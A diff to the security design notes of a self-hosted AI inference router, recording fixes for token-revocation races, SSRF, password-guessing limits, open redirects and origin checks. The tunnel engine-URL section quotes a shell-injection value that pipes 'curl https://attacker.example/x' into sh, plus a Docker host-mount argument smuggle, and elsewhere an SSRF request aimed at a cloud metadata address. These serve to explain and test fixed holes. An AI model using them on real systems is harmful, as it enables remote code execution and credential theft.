@@ -320,6 +320,18 @@ stops authenticating at the next handshake), and delete — a tombstone also clo
 traffic. A suspension is not one of them either: it stops routing to a host, and leaves its agent
 connected (#292).
 
+**"Next handshake" means next admission, not next TCP connection (#948).** `/tunnel` authenticated the
+bearer token *before* `accept()`, then waited up to 10 s for the agent's `hello` frame, and registered
+whatever arrived. A revocation can land inside that wait, and the close-on-revoke path looks in the
+connection registry — where a socket that has not said `hello` has never appeared. So a peer holding a
+token that had just been revoked or rotated sent `hello` at the end of the wait, was registered, and the
+server was marked online; after a rotation it displaced the agent the new token had been minted for,
+because `register()` is one-connection-per-server and closes what it replaces. The handler therefore
+repeats the same token lookup after `hello` and registers only a row that still exists and still matches
+this socket: the credential is checked at the moment it buys something, not only at the moment the
+connection is politely accepted. `tests/test_tunnel_revoked_token_registration.py` pins both switches, the
+displacement, and the control that a current token still gets its `welcome`.
+
 ### Erasing an account, by its owner or by an administrator (#294)
 
 A suspension (§4) stops an account's work and leaves its rows. Only deletion removes the identity the
@@ -352,10 +364,16 @@ socket, and "deleted" would come to mean two things. What that cascade does:
 - **Client keys are revoked, not deleted**, and **servers and virtual profiles are tombstoned, not
   removed**, so `ServerMetrics` and `RequestLog` keep their attribution and the §9 foreign keys are never
   orphaned. Grant rows (`ServerUser`, `ProfileUser`) go, and the live tunnel sockets close (#168 gap 1) —
-  an erased account's agent cannot reconnect, unlike a suspended one. The cascade drops that account's
-  entries from the process-local key cache (`evict_user_keys`), so the keys stop on the worker that
-  performed the erasure at once without discarding any other account's cached principal (#449); other
-  workers of a multi-worker deployment stay bounded by the ≤60 s lookup TTL below.
+  an erased account's agent cannot reconnect, unlike a suspended one. The erasure drops that account's
+  entries from the process-local key cache (`evict_user_keys`) **after the cascade commits**, beside the
+  parked-owner flush #395 already puts there, so the keys stop on the worker that performed the erasure
+  at once without discarding any other account's cached principal (#449); other workers of a
+  multi-worker deployment stay bounded by the ≤60 s lookup TTL below. Evicting *inside* the cascade was
+  #959: that function never commits, and the work between its eviction and its caller's commit — the
+  argon2 hash for the tombstone's unusable password, then every server and pool tombstoned and the grant
+  rows deleted, each an await — was a window wide enough for a concurrent `/v1` request to read the
+  still-unrevoked key and cache the principal again for the full TTL. A cache flush that lands before
+  the fact it protects is visible is not a flush; it is a miss with extra steps.
 - **What happens to work in progress is the tombstone's semantics, and they are harsher than the
   switch's.** Tombstoning is a *disappearance* event: a tunnel server's running **and** queued requests
   end with its socket, because the endpoint fails them on disconnect (`fail_all`, then `fail_server`) —
@@ -602,6 +620,17 @@ recovery path for a lost credential — is in [`authentication.md`](authenticati
   load state, context length, capabilities, cost and speed, their error log, and the degraded
   retry time (`#194`: a grantee sees that an engine is unreachable, not when its owner's next
   probe runs).
+* **A routing-blacklist entry does not name a server its viewer cannot see** (#962). Exclusions are
+  created by `server_id` over REST, and the caller's own list resolved that id's name unconditionally,
+  so walking 1, 2, 3… read back the name of any machine in the fleet — a name #206 withholds, because a
+  server name is the prefix of every public model id on it. Both readers of an entry (the REST rows and
+  the Profile page's table) now go through `analytics.server_is_visible()`, the single-row form of the
+  fleet rule the Analytics and Servers pages already use: own it, it is shared with everybody, or a
+  specific grant names this account. A withheld name is `null` on the API and `server #<id>` on the
+  page, and an entry pointing at a deleted server keeps its name for the owner and loses it for
+  everybody else. A username is still named, because #645 publishes usernames to every signed-in
+  account; whether `POST /blacklist` should answer differently for a target the caller cannot see,
+  rather than confirming that the id exists, is a ruling on #691's own wording and is its own ticket.
 * **Other tenants' identities are not shared with a server owner** (#206). A server owner's
   analytics window includes the traffic other accounts caused on their servers — that is their
   load — but those rows read **another user** / **another user's key** with no `user_id`/`key_id`,
@@ -739,7 +768,7 @@ So a suspension is now a **gate on live account state**, never a write to the fl
 |---|---|
 | Routing to any server the account owns — its own, and every grantee's | `proxy/eligibility.inactive_owner_ids`, one query per request; `is_live`/`_is_live` take an explicit `owner_active` so no caller can default a parked server to live |
 | Its client keys authenticating on `/v1` | `auth/keys.py` (bounded by the ≤60 s cache window above) |
-| Creating a server, minting a client key, creating a virtual profile, minting an admin API token, regenerating a tunnel credential, enabling a server | `auth/deps.require_active_account` on the REST routes, `_refuse_suspended_write` on the panel forms; `admin/cascade.owner_account_active` keeps the enable guard. Revoking stays open on every credential, including `DELETE /admin/api/v1/tokens/{id}` (#356) — a parked account keeps the levers that reduce its exposure |
+| Creating a server, minting a client key, creating a virtual profile, minting an admin API token, regenerating a tunnel credential, enabling a server, adding a notification channel, adding a routing exclusion | `auth/deps.require_active_account` on the REST routes, `_refuse_suspended_write` on the panel forms (#956 added the two Profile doors that had the REST gate and not the page one, including *Send a test*, which dials the stored target); `admin/cascade.owner_account_active` keeps the enable guard. Revoking stays open on every credential, including `DELETE /admin/api/v1/tokens/{id}` (#356) — a parked account keeps the levers that reduce its exposure |
 | The health cycle probing or re-probing its engines, and `POST /servers/{id}/refresh` | `monitor/health.py` skips the server **without advancing the offline backoff** (#32 — a suspension says nothing about the machine), `proxy/discovery.discover_server` returns before dialling, and both surfaces answer `403` rather than `502`/unreachable |
 | A model hosted only on a parked fleet | `403 owner_disabled` (§9) with no `Retry-After`: retrying cannot change an account's state. A model with at least one genuinely retryable host still answers `503` `model_unavailable` (#64's "retrying is honest" rule) |
 | Its administrative authority — every door that lets one account act on another's objects | `auth/account_state.admin_authority_holds`, read by `require_admin`, `_require_admin_page` **and every owner-or-admin helper and fleet-wide scope** (`#944`, see below). Safe because the last-active-admin guard means an active administrator always exists (§10.4) |
@@ -946,8 +975,25 @@ Both halves read the address through `net.client_ip`, so they follow the same tr
 `X-Forwarded-For` is read only when the connection came from an address in `trusted_proxy_cidrs`, and
 then from the right end of the chain, so a forged header buys no fresh bucket. An address the router
 cannot work out shares one bucket rather than getting a free one. State
-is process-local and bounded (LRU cap plus idle pruning), so a run across many usernames or addresses
-cannot grow the guard itself.
+is process-local and bounded, so a run across many usernames or addresses cannot grow the guard
+itself. The bound has **two axes** (#957):
+
+* **How many keys** each store holds — the LRU cap, plus idle pruning for buckets. The two
+  storm-cooldown maps now take that same cap as the stores beside them; an evicted cooldown means that
+  username or address notifies again on its next crossing, which is a duplicate event rather than an
+  open door.
+* **How long one key is.** `/login` is a public form, so its username field arrives at 64 KiB (#448)
+  with no length check of its own, and a cap on entries alone would leave the bytes per entry to
+  whoever posts the form. `admin/login_guard.py::_guard_key` caps the folded name at
+  `names.MAX_NAME_LEN` (120 — the `maxlength` every other typed-name input declares), and the capped
+  key is what the backoff, the Users page's guard table, the `login_storm` event and its log line all
+  read. A spray of oversized names therefore cannot grow the guard by the field cap times the entry
+  cap, and cannot put a 64 KiB string into a log line or onto the notification bus.
+
+The cap is on what the guard **holds**, not on what the database accepts: a stored name longer than
+120 characters is not refused anywhere, and signing in with it still works, because the credential
+comparison runs on the submitted name while only the guard's key is shortened. Two hypothetical names
+sharing a 120-character prefix would share one backoff — the cost worth paying for a bound that holds.
 
 **Single process is part of the guarantee.** Guard state, and the `/v1` rate limiter too, are
 per-process dictionaries: N workers multiply the attempts an attacker gets by N, and the same applies
@@ -998,9 +1044,41 @@ default, per #451 — a stranger cannot reach "active account" with it, and wher
 is a name-existence oracle and nothing more. What the ticket changed is the **reach** of that oracle:
 the throttle in front of it is the control, and the deployment-wide budget in the section below is the
 half of it a run cannot move by changing source address.
-The admin REST surface needs no throttle — `lr-admin-…` tokens are 256-bit random. `/profile/password`
-verifies the current password, but only for a request that already holds a session, so it is not an
-unauthenticated guessing surface.
+The admin REST surface needs no throttle — `lr-admin-…` tokens are 256-bit random. What it does need
+bounding is the door that asks for the **password** again: a request holding somebody's session cookie
+or admin token is authenticated, and on the three routes that re-verify the current password that
+credential buys a new password, or an erasure — which is #954's section below.
+
+### Confirming the password again is bounded too (#954)
+
+`/login` is not the only door that asks for a password. Three authenticated routes re-verify the
+caller's **current** password, and each of them called `verify_password_async` directly, with the
+sign-in guard sitting on `/login` alone:
+
+| Door | What a match does |
+| --- | --- |
+| `POST /profile/password` | sets a new password and signs out every other browser of that account (#276) |
+| `POST /profile/delete` | erases the account, beyond any undo (#294) |
+| `POST /admin/api/v1/users/me/delete` | the same erasure over REST |
+
+So a session cookie or an admin token somebody else holds could loop guesses for the current password
+at Argon2 speed: one verify is about 44 ms paid off the event loop (#398) and at most three run at
+once, so roughly sixty guesses a second. A match on these doors is worse than a match on
+sign-in — it installs a password the attacker chose, or deletes an account that cannot be restored.
+
+`password_verify_limit_per_min` (default `5`) is a token bucket keyed on the **account**, the same
+shape and the same reasoning as #793's `key_identify_limit_per_min`: the door is authenticated, so a
+per-address figure would let one stolen session guess faster by arriving from elsewhere. The charge
+lands **before** the comparison, because that comparison is the work being bounded, and a refused
+attempt never runs it. A match refunds the token, so mistyping once costs nothing and only failures
+spend — which is exactly what a guessing run produces. Excess is answered `429` with `Retry-After` over
+REST, and the same sentence as a flash on the page. `0` turns it off, and the state is process-local
+like every other bucket in this section, so N workers multiply the rate by N.
+
+What it buys is a rate, not a stop: five confirmations a minute against a door that would otherwise
+answer sixty a second is a hundred and twenty-fold slowdown an attacker can still maintain, and whoever holds a valid session is already inside that account's authority. The point is
+that the router's CPU is spent on guessing only at the rate an operator chose, and that the run leaves
+a trace — a `password_verify_capped` line naming the account and the wait, never the password.
 
 ### Sign-up submissions are throttled twice (#290, #452)
 
@@ -1120,6 +1198,34 @@ refused. `tests/test_invite_single_use_race.py` pins four simultaneous arrivals 
 against three, an expired code that spends nothing, and one ordinary sign-up whose account can still sign
 in.
 
+### A new account cannot take a machine's name (#958)
+
+A public model id is split on its first slash, so `<server-name>/<model>` and
+`<username>/<profile>` are **one** namespace, and `proxy/eligibility.py` resolves a prefix as a server
+first. #207 therefore put both tables behind every server create and rename: `server_name_taken()` asks
+the server table and the user table and says which half collided. The account paths never asked the
+server table — `username_taken()` was the whole check on all five doors (`POST /signup`,
+`POST /admin/api/v1/users`, the Users page's create form, and both approve routes) — so a stranger could
+sign up as `gpu1` while a live machine was called `gpu1`. Nothing failed at the door; the two simply
+shared one prefix, that account could never address its own profiles by name, and every list showing
+both reads as one owner until somebody clicks the wrong row. That is #677's shadowing complaint arriving
+from the other side of the namespace.
+
+`account_name_taken()` is the mirror of `server_name_taken()`, on every account-creating and
+approving path on both surfaces. It names which half collided, because the two need different answers
+from the applicant: another account's name means *choose another name*, a server's name means
+*understand the id format before you can pick one* (#452 ruled sign-up says which field collided rather
+than a flat "taken"). A refused approval leaves the pending request in place, so an applicant whose name
+became a machine's is still queued rather than silently deleted.
+
+Both halves keep their existing meanings: uniqueness is **active-scoped**, so a tombstoned server
+releases its name to an account, and it is **folded**, so `Alice` cannot be signed up beside a live
+`alice` nor beside an `Alice` machine. What remains open is the storage half of the same finding — the
+check is application-level over byte-exact indexes, so two concurrent case variants can both commit and
+the later one can never sign in, because login resolves a name case-insensitively with
+`order_by(User.id)`. A folded constraint needs a ruling about case-variant rows that already exist on a
+live deployment, so it is its own ticket rather than part of this fix.
+
 <!-- copy keep 0226c #431 -->
 **The MCP port is a third surface and now has its own credential (#272).** `buncha-ai-mcp` presents
 `BUNCHA_AI_ADMIN_TOKEN` to the router, but nothing used to authenticate the clients connecting to
@@ -1182,6 +1288,24 @@ already lets an account dial private addresses through its own `direct`-mode ser
 `allow_private_engine_urls=True`. Putting user targets under that switch instead would be a new policy
 and a ruling, not a default. `proxy/ssrf.py::notification_target_verdict` is the guard, and it runs on
 the write, never on the dial path (#284's rule that a render pays no DNS).
+
+**The operator's own Gotify URL got the same two checks (#955).** #325's exemption was written for the
+shape that leaks a credential, and it left the deployment-wide `notify_gotify_url` answering no address
+question at all: `PUT /settings {"notify_gotify_url": "http://169.254.169.254/…", …}` stored, and the
+next event POSTed the stored `X-Gotify-Key` to the cloud metadata endpoint. Two rules now sit on the
+write, in `settings_runtime._pair_rule` rather than in `_coerce` — which is what keeps them off the load
+path, where a transient DNS failure would drop the stored override and boot the instance on the
+environment's value, the #390 failure mode a guard must not introduce:
+
+| Rule | What it refuses, and what it does not |
+| --- | --- |
+| Always-blocked tier | An address in that set is refused at the save, whether typed as an IP or reached through a name that resolves there (`proxy/ssrf.py::notification_target_verdict`, with the same mapped-IPv6 normalisation as §6's engine guard). A **private or loopback** Gotify is still accepted — that is #683's recorded exemption, and `allow_private_engine_urls` does not govern notification targets. A host that does not resolve is **not** refused here: `notify/providers.py`'s `gotify_url_problems` already says it on the card and on the save that wrote it, as a warning, and turning that into a refusal would refuse an unrelated Save whenever DNS is briefly down. |
+| The URL and the app token are one pair | Moving Gotify to a **different host** is refused unless `notify_gotify_token` is written in the same save. The token is never returned to a caller (#325) and an empty box on the page means *keep what is stored*, so a save naming only the URL would otherwise dial the new host with a credential nobody handed it — the door #955's finding is the other half of. A port or path change on the same host is not a host change: the token travels as a header to that host. Resetting the token first, or sending both values in one save, is the way through; the refusal names both keys and quotes neither the URL nor the token. |
+
+Both refusals are on the write doors the same way #259 made settings writes atomic: nothing else in the
+document moves when one of them fires. The residual is the one every settings write shares — whoever
+holds an admin credential can aim this router at any host the SSRF tiers permit, and env-supplied URLs
+are the operator's own configuration rather than a validated write.
 
 **Uvicorn's access log is a second stream**, and it prints the request target it was handed rather
 than anything structlog redacts. `/v1/realtime` accepts a browser's credential as `?access_token=…`,
@@ -1372,9 +1496,57 @@ connected — and the importer's `connect_mode` defaults to `tunnel` when the en
 default meant such an entry skipped the guard on a row that is really `direct`, and stored the metadata
 address, a private address while `allow_private_engine_urls` is off (#277), or a URL carrying
 credentials (#275), which discovery and the proxy then dialled. The row's mode decides, because an import
-never changes it; a `tunnel` row's URL is still not validated, since the router dials nothing there
-(#283). Both doors are covered — `POST /config` and the #336 route an ordinary account holds for its own
-rows.
+never changes it; a `tunnel` row's URL is not put through the address guard below, since the router dials
+nothing there (#283) — the shape rule in the next subsection is what applies instead. Both doors are
+covered — `POST /config` and the #336 route an ordinary account holds for its own rows.
+
+### A tunnel server's engine URL is checked for shape, because it is printed as a command (#951)
+
+The address guard above answers "may **this process** connect there", and a tunnel server's `engine_url`
+is dialled by the agent on the inference host, so that question has no answer for it and validation ran
+only on `direct` rows. The value is still not inert: `command.py` writes it into the
+`docker run … -e ENGINE_URL=…` command the create response returns, the Servers card prints, and
+`GET /servers/{id}/connect-instructions` re-prints. Before #951 those values were wrapped in double
+quotes and escaped nothing, so a tunnel row created with
+
+```text
+http://127.0.0.1:8000" ; curl https://attacker.example/x | sh #
+```
+
+came back as a command that ran `curl … | sh` as the operator who pasted it, and
+`x" --privileged -v /:/host "` asked Docker for the host filesystem. Server create is open to any active
+account, and the create route is owner-**or**-admin, so a foreign row's payload reached an admin's
+clipboard too.
+
+Two layers hold now. `proxy/ssrf.validate_tunnel_engine_url` refuses at the write anything that is not an
+http(s) URL with a host, carries credentials (#275), contains a character a shell acts on — whitespace,
+quotes, backtick, `$`, backslash, `;`, `|`, `&`, redirection, parentheses, control bytes — or cannot be
+parsed by httpx (#260). It makes **no DNS lookup**: the answer belongs to the inference host, and sending
+a caller-supplied name through this machine's resolver for a URL this machine never connects to is a
+primitive worth not having. Loopback and LAN hosts remain the normal values, which is what the tunnel
+mode exists for.
+
+`generate_docker_command` then runs every interpolated value through `shlex.quote`, so a row written
+before the guard existed is reprinted as one argument rather than as a second command —
+`connect-instructions` deliberately does not refuse those rows (#62), and refusing them would strand a
+working deployment. The image and the container-name prefix are the same line of the same command, so
+`tunnel_image` is validated at the write as an image reference and `tunnel_container_name` as a
+Docker-legal name (#780's rule for `public_url`, applied to two settings that had only "non-empty"); the
+generated name is coerced as well.
+
+All four doors check it: REST create and PATCH, the register and edit forms, and both config-import
+doors on create and on update. A refusal is `422` on the REST API, an error flash on the page, a skipped
+entry with a warning on import. `tests/test_docker_command_injection.py` reads the generated command the
+way a shell would — `shlex.split`, then look for a second command — and pins that an ordinary URL is
+still printed unquoted.
+
+The authority in `ROUTER_URL` is also checked (`command._CLEAN_NETLOC`), which closes the case where a
+request arrives with an authority nothing validated: Starlette parses the `Host` header with its own
+`_HOST_RE` and falls back to the ASGI scope's server when the header does not match, so shell
+metacharacters were already refused upstream (measured over a raw socket), but an authority that reaches
+`tunnel_ws_url` with nothing behind it produced `ws:///tunnel` — an agent told to dial nothing. A
+well-formed `Host` still selects the dial-back address whenever `public_url` is blank, which is #10.3's
+rule rather than an oversight, and is logged as its own question.
 
 ### What the `true` default assumes: who may register (#451, ruled 2026-12-13)
 
@@ -1649,6 +1821,12 @@ waved through.
   keeps the TCP peer. Behind a proxy you list the proxy, because an entry is what makes its header
   worth more than the peer, and the address it yields is what this allow list and the sign-in and
   sign-up caps then key on.
+* **Every `X-Forwarded-For` header counts, not just the first (#965).** A header may repeat, and a
+  front proxy that appends a second one instead of comma-merging into the first is ordinary
+  behaviour. The order the headers arrived in is the order of the chain, so the caller's own entry
+  sits in the first header and the address the proxy saw in the last; reading only the first made
+  the caller's invention the answer while the right-to-left walk was still believed to prevent that.
+  All headers of the name are now joined into one chain before the walk starts.
 
 There is deliberately no "trust the last N hops" knob: a count is wrong the moment somebody adds a CDN,
 and it fails open. The worked Caddy example, the Docker-address detail and the two-request check are in
@@ -1719,6 +1897,18 @@ stored one, and a read of it returns only the marker.
   such form still needs a session cookie or a bearer credential, which is the thing that cannot be forged.
   `auth/serializers.py` deliberately has no third serializer for it (#804), and
   `tests/test_cookie_forgery.py` fails if one appears without that decision being made again.
+* **The language switch cannot send the browser to another host (#963).** `POST /locale` carries the
+  page the control was pressed on, so its return target is caller-supplied and is checked rather than
+  trusted. A leading-slash test is not enough: `/\evil.example` starts with a slash and is not
+  `//`, and Chrome, Firefox and Safari all normalise a backslash in a `Location` header into a slash,
+  so the router believes it redirected to a path while the browser goes to another host — a phishing
+  shape the panel must not offer, even though the form carries a CSRF token (#448) and a token is
+  trivial to get on any page of the panel. The rule is what the redirect needs rather than the shape
+  the caller typed: no scheme, no authority, no backslash, no control byte (a tab or CR in a path is
+  header splitting), and a leading slash that is not doubled, decided through `urlsplit` rather than a
+  prefix test. The referer fallback is judged by the same predicate, because a referer is
+  caller-supplied too and its path can carry either shape. With nothing usable the answer is `/`; the
+  switch still happens, and the viewer lands on this origin.
 * **This project ships no certificate provisioning (#807).** The router serves plain HTTP and whatever
   fronts it holds the key — no front-end image, no ACME service, and no variable naming a domain or a
   Let's Encrypt address. For a box with no managed proxy in front of it,
@@ -1737,6 +1927,19 @@ stored one, and a read of it returns only the marker.
   forms, the `includeSubDomains` and `preload` cautions, and why `max-age=0` is an opt-out rather than a
   weak value are in [`self-host-https.md`](self-host-https.md) §7; `secprobe` reports the header as its own
   advisory verdict line so a live run can see whether it is there (#444).
+* **A cookie-authenticated admin API write must come from this origin (#964).** `SameSite=Lax` keeps a
+  browser from sending `lr_session` on a cross-site POST, and the REST surface carries no CSRF field to
+  compare — bodies there are documents an agent builds, not forms. That flag was documented as the whole
+  protection, which is more than a browser's rule delivers: Lax's POST half has a grace window for a
+  cookie set within the last two minutes in Chrome, and a non-browser client chooses its own headers. So
+  `admin/origin_guard.py` answers it on one floor above the whole `/admin/api/v1` prefix — thirteen
+  routers declare that surface, and a check added per router is #600's gap with a different name — and
+  it refuses on evidence rather than on absence: `Sec-Fetch-Site: cross-site`, or an `Origin` whose
+  authority is neither this request's `Host` nor `BUNCHA_AI_PUBLIC_URL`, or `Referer` when no `Origin`
+  was sent. A request with none of those headers is a scripted client and is allowed; a request carrying
+  a `Bearer` credential is not judged at all, because a token cannot be attached by another site's page
+  (CORS grants no credentials, `docs/api.md` §9). Reads are untouched, and the page surface keeps its
+  double-submit token, which is the stronger check where a form exists to carry it.
 * **The router's own outbound leg to a direct engine is only as private as its URL (#284).** TLS on
   the client-facing side does not encrypt `engine_url`; a `direct` row on plain `http://` to a public
   address sends prompts, answers and the engine key in the clear, and the router badges it as
@@ -1813,7 +2016,10 @@ no other module can test.
   are bounded by a fixed 2 MiB: the config import is refused with 413 before `yaml.safe_load` sees it —
   an unbounded YAML document is an out-of-memory router — and the two large forms refuse an oversized
   submission before the form is parsed, since Starlette buffers a form (including any file field) with
-  no limit of its own. The senders are accounts the router already trusts, so this is memory hygiene and
+  no limit of its own. Those self-guarded routes decide their own tighter ceiling from the **bytes the
+  guard measured**, not from `Content-Length` (#953): a chunked submission announces no length, so the
+  header-only check was vacuous and the handler read the whole body anyway. The senders are accounts the
+  router already trusts, so this is memory hygiene and
   a boundary rule — a bound belongs to the surface, so the next admin route that reads a body cannot
   skip it by accident.
 * Failover only happens **before the first byte**; once a stream has started it is not retried,
@@ -1829,6 +2035,28 @@ no other module can test.
   long the generation is. `docs/api.md` §3 explains why streamed generations are deliberately outside
   the cap, and #106's load pass is what measured the cost of having no such bound (+50 MB RSS for a
   48 MB answer).
+* **The router's own reads of an engine are bounded as well, at a ceiling of their own (#949).** The
+  bullet above is the caller's door. The router also asks engines things for itself — `GET /v1/models`,
+  the fingerprint battery's GETs and POSTs, the `OPTIONS` control, a warm probe, a benchmark press — and
+  those went through plain `client.get` / `client.post`, which put the whole answer in RAM before the
+  caller saw a status line. Naming an engine URL is the whole feature, so any active account could point
+  a server at a host that answers a health probe with a multi-gigabyte chunked body, and that read runs on
+  tunnel connect, on direct create, and every `health_check_interval_s` afterwards, in the one process
+  serving everyone else. The tunnel registry's unread-bytes bound never fired there because `client.get`
+  drains frames as they arrive, so nothing ever accumulated *unread*. `proxy/body_limit.py:read_bounded`
+  is the ceiling for that traffic — the same two checks as the caller's cap (an announced
+  `Content-Length` is refused before a byte is consumed; a running total catches a chunked answer or a
+  header that understates) — at **4 MiB** rather than 64: a model list, a native state document and a
+  validation reply are kilobytes, so the caller's ceiling times the number of servers on a box was still
+  an out-of-memory router. Lowering `max_response_body_bytes` lowers this too; raising it does not. An
+  engine over the cap is read as "no answer", which is what every one of those paths already means by a
+  transport failure, and the refusal is logged naming the method and path rather than leaving the server
+  looking merely offline. A catalog is bounded on the other axis too: at most **1000** advertised models
+  per cycle (`discovery.MAX_ADVERTISED_MODELS`), because a model's cost is per model — the row, the
+  enrichment fan-out on families that read `/api/show` per id, and every routing table that lists what a
+  server hosts — and the truncation is logged with the count that was dropped.
+  `tests/test_probe_response_bounds.py` pins both, including that a *valid* multi-megabyte model list is
+  refused rather than parsed into rows nobody loaded.
 
 ---
 
@@ -2037,6 +2265,7 @@ setting therefore cannot be added to the code and quietly missed here, or left h
 | `login_backoff_max_s` | `60` | live | The longest one sign-in attempt is held. `0` turns the delay off; the address cap below still applies. | §4 |
 | `login_ip_limit_per_min` | `60` | live | Sign-in attempts per minute from one address, charged before the password is checked. `0` turns it off. | §4 |
 | `key_identify_limit_per_min` | `10` | live | Key lookups per minute from one signed-in account, on either door of the paste-a-key identify form — charged before the lookup, refunded when the value matches one of the account's own keys, so only misses cost. `0` turns it off. | §2 |
+| `password_verify_limit_per_min` | `5` | live | Password confirmations per minute from one signed-in account, across the three doors that ask for the current password again: change it, erase the account on the Profile page, and that erase over REST. Charged before the password comparison, refunded when it matches, so only failures cost — and a refused attempt never compares. `0` turns it off. |
 | `allow_anonymous_access` | `false` | live | Whether `/v1` answers at all without a client key. Refused while the keyless address cap below is `0`, in both directions. | §7 |
 | `anonymous_max_request_body_bytes` | `1048576` | live | The body ceiling for a keyless request, enforced before routing; only ever tighter than the general request cap. | §7 |
 | `rate_limit_per_key_per_min` | `0` | live | Requests per minute per client key. `0` means uncapped, which is the shipped default — a key is a bearer token, so this is the cap that bounds what one leaked key can spend. | §7 |
